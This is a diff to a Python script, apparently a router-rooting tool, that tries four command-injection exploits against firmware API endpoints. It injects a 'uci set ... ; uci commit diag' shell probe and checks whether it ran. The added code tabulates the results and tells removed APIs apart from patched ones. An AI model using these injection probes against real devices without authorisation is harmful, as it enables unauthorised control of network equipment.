@@ -81,13 +81,16 @@ gw.set_diag_iperf_test_thr(20)
 vuln_test_num = 82000011
 exec_cmd = None
 exp_list = [ exploit_2, exploit_1, exploit_3, exploit_4 ]
+exp_results = []
 for idx, exp_func in enumerate(exp_list):
     exp_test_num = vuln_test_num + idx
     res = exp_func(f"uci set diag.config.iperf_test_thr={exp_test_num} ; uci commit diag")
     #if '"code":0' not in res:
     #    continue
     iperf_test_thr = gw.get_diag_iperf_test_thr()
-    if iperf_test_thr == str(exp_test_num):
+    executed = (iperf_test_thr == str(exp_test_num))
+    exp_results.append((exp_func.__name__, executed, (res or '').strip()))
+    if executed:
         exec_cmd = exp_func
         break
     time.sleep(0.5)
@@ -96,7 +99,19 @@ for idx, exp_func in enumerate(exp_list):
 gw.set_diag_iperf_test_thr(20)
 
 if not exec_cmd:
-    raise ExploitNotWorked('Exploits "arn_switch/start_binding/set_mac_filter/datacenter7" not working!!!')
+    # Distinguish "API removed" from "API exists but rejects the parameters":
+    # a 404/HTTP error means the handler is gone, 'ParameterError'/'code' in the
+    # JSON body means the endpoint is still there but the firmware validates its
+    # input now. This is the difference between an old firmware and a patched one.
+    print('')
+    print('Exploit test results (executed = shell command actually ran):')
+    for name, executed, resp in exp_results:
+        print('  {:<14} executed={:<5} response={}'.format(name, str(executed), resp[:120] or '<empty>'))
+    print('')
+    raise ExploitNotWorked(
+        'Exploits "arn_switch/start_binding/set_mac_filter/datacenter7" not working!!! '
+        'See the table above: HTTP 404 means the API was removed in this firmware, '
+        '"ParameterError" means the API still exists but the parameters are validated now.')
 
 if exec_cmd == exploit_1:
     print('Exploit "arn_switch" detected!') 
